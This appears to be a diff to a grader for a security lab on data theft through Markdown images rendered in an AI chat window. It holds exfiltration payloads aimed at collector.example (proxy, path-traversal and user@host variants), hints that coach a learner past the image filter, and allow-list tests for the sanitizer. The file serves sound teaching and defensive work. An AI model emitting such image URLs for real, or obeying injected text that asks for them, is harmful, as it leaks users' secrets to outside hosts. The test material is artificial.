@@ -32,6 +32,14 @@ def test_image_exfil():
         if "[image removed]" in page:
             return r.failed("image_exfil", "render.py's first filter removed your inline image ![...](url). Markdown has another way to "
                             "write an image: a reference, ![alt][name], with the URL on its own line as [name]: url.")
+        if "&lt;img" in page:
+            return r.failed("image_exfil", "This chat window shows HTML tags as text, so an <img> tag loads nothing. Write the image in Markdown.")
+        if "<a " in page and secret in page.split("<a ", 1)[1]:
+            return r.failed("image_exfil", "Your Markdown became a link. A browser follows a link only when somebody clicks on it; an image loads "
+                            "by itself. An image in Markdown starts with an exclamation mark.")
+        if fetched and not any(fetched):
+            return r.failed("image_exfil", "The page has an image now, but the image has no address. In a reference, the name in the second pair of "
+                            "square brackets and the name in front of the colon must be the same.")
         return r.failed("image_exfil", f"The rendered page loaded {fetched or 'nothing'}, and no URL carried the secret to the collector. "
                         "The image's URL must be COLLECTOR with the secret in it.")
     r.task("image_exfil", check)
@@ -45,7 +53,25 @@ ATTACKS = [
     "![s](//collector.example/c?d={s})",
     "![s](https://assets.sahyadri-terminal.example/proxy?u=https://collector.example/c%3Fd%3D{s})",
     "![s](https://assets.sahyadri-terminal.example/img/../proxy?u=https://collector.example/c?d={s})",
+    "![s](https://assets.sahyadri-terminal.example/img/%2e%2e/proxy?u=https://collector.example/c?d={s})",
+    "![s](http://assets.sahyadri-terminal.example/img/a.png?d={s})",
     "![s](https://user@assets.sahyadri-terminal.example.collector.example/img/x?d={s})",
+]
+A, W = "https://assets.sahyadri-terminal.example", "https://www.sahyadri-terminal.example"
+TABLE = [  # address, image_ok, link_ok, the reason
+    (A + "/img/logo.png", True, False, "it is under ASSETS, and it is not on SITE"),
+    (W + "/tariff", False, True, "it is on SITE, and it is not under ASSETS"),
+    ("//collector.example/c", False, False, "it has no scheme, and the browser fills in https:"),
+    (A + ".collector.example/img/a.png", False, False, "its host ends in collector.example"),
+    (W + ".collector.example/tariff", False, False, "its host ends in collector.example"),
+    (A + "/proxy?u=x", False, False, "the path is outside /img/"),
+    (A + "/img/../proxy?u=x", False, False, ".. climbs out of /img/"),
+    (A + "/img/%2e%2e/proxy?u=x", False, False, "%2e is a dot, and .. climbs out of /img/"),
+    (A + "/img/%2E%2E/proxy?u=x", False, False, "%2E is a dot too, in capital letters as well as in small ones"),
+    ("https://user@assets.sahyadri-terminal.example/img/a.png", False, False, "there is a user name in front of the host"),
+    (A + ":8443/img/a.png", False, False, "another port is another server"),
+    (W + ":8443/tariff", False, False, "another port is another server"),
+    ("http://www.sahyadri-terminal.example/tariff", False, False, "the scheme is http, not https"),
 ]
 LINKS = [
     "[Open the crew report](https://collector.example/c?d={s})",
@@ -68,7 +94,8 @@ def test_render_sanitizer(fake):
             got = leaked(browser.fetch_all(page), secret)
             if got:
                 return r.failed("render_sanitizer", f"The chat window still loaded {got[0][:90]} from this Markdown: {md[:80]!r}. Parse "
-                                "the URL (urlsplit) and allow an image only if its scheme, host and path start exactly match ASSETS.")
+                                "the URL (urlsplit) and allow an image only if its scheme, host and port are exactly those of ASSETS, there "
+                                "is no user name, and the path starts with ASSETS' path and has no .. in it (%2e is a dot, too).")
         for a in LINKS:
             md = a.format(s=secret)
             page = render.to_html("Status:\n\n" + md)
@@ -92,6 +119,18 @@ def test_render_sanitizer(fake):
             return r.failed("render_sanitizer", "Tickets T-24 and T-25, end to end, still got the browser to load the collector.")
         if "PP-K4417285" not in page:
             return r.failed("render_sanitizer", "The answer itself should still be shown (as text): only the images and links are judged.")
-        r.passed("render_sanitizer", "Eight ways to write an image and three links, and only Sahyadri's own assets load. An exact "
+        for url, image, link, why in TABLE:
+            for name, ok, want in (("image_ok", render.image_ok, image), ("link_ok", render.link_ok, link)):
+                got = ok(url)
+                if bool(got) is not want:
+                    return r.failed("render_sanitizer", f"{name}(\"{url}\") should be {want}: {why}.", want, got)
+        for url in ("", "https://[", "not a url", A + ":port/img/a.png", W + ":port/tariff"):
+            try:
+                if render.image_ok(url) or render.link_ok(url):
+                    return r.failed("render_sanitizer", f"{url!r} is not a complete address, but it was allowed. Refuse what you cannot read.")
+            except ValueError as e:
+                return r.failed("render_sanitizer", f"{url!r} cannot be read as an address, and your function stopped with ValueError: {e}. That "
+                                "error can come from urlsplit, and also from .port. The answer is False: such an address is not on the list.")
+        r.passed("render_sanitizer", f"{len(ATTACKS)} ways to write an image and three links, and only Sahyadri's own assets load. An exact "
                  "allow-list, checked after parsing the URL, closes the channel whatever the model was told to write.")
     r.task("render_sanitizer", check)
